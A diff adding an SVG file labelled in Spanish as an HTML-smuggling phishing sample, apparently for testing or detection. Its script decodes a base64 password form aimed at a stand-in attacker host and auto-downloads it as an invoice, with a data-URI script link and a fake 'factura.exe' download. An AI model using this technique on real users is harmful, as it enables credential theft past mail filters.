@@ -1,0 +1,12 @@
+<!-- Phishing (HTML smuggling): el SVG arma un HTML dentro del navegador y lo descarga o lo abre sin pasar por los filtros -->
+<svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" width="40" height="20" viewBox="0 0 40 20">
+<rect id="dibujo" width="40" height="20" fill="#2f5d46"/>
+<script><![CDATA[
+    var html = atob('PGZvcm0gYWN0aW9uPSJodHRwczovL2F0YWNhbnRlLmVqZW1wbG8iPjxpbnB1dCBuYW1lPSJwYXNzIj48L2Zvcm0+');
+    var blob = new Blob([html], { type: 'text/html' });
+    var a = document.createElementNS('http://www.w3.org/1999/xhtml', 'a');
+    a.href = URL.createObjectURL(blob); a.download = 'factura.html'; a.click();
+]]></script>
+<a xlink:href="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg=="><text x="2" y="12">Ver la factura</text></a>
+<a href="data:application/octet-stream;base64,TVqQAAMAAAAEAAAA//8AALgA" download="factura.exe"><text x="2" y="18">Descargar</text></a>
+</svg>
